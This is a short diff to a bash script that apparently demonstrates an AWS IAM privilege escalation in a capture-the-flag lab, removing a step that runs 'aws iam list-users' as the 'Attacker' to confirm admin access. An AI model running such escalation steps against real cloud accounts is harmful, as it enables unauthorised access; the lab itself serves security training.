@@ -173,17 +173,8 @@ if [[ ! $NEW_IDENTITY == *"$ADMIN_ROLE_NAME"* ]]; then
 fi
 echo -e "${GREEN}✓ Verified identity as $ADMIN_ROLE_NAME${NC}\n"
 
-# [EXPLOIT] Step 6: Verify admin permissions with assumed role
-echo -e "${YELLOW}Step 6: Verifying admin permissions with assumed role${NC}"
-echo "Attempting to list IAM users..."
-show_cmd "Attacker" "aws iam list-users --max-items 3 --output table"
-if aws iam list-users --max-items 3 --output table; then
-    echo -e "${GREEN}✓ Successfully listed IAM users!${NC}"
-    echo -e "${GREEN}✓ ADMIN ACCESS CONFIRMED${NC}"
-else
-    echo -e "${RED}⚠ Unexpected: Cannot list IAM users${NC}"
-    exit 1
-fi
+# [EXPLOIT] Step 6: Escalation is proven by the CTF flag capture step
+echo -e "${YELLOW}Step 6: Escalation is proven by the CTF flag capture step${NC}"
 echo ""
 
 # [EXPLOIT] Step 7: Capture the CTF flag
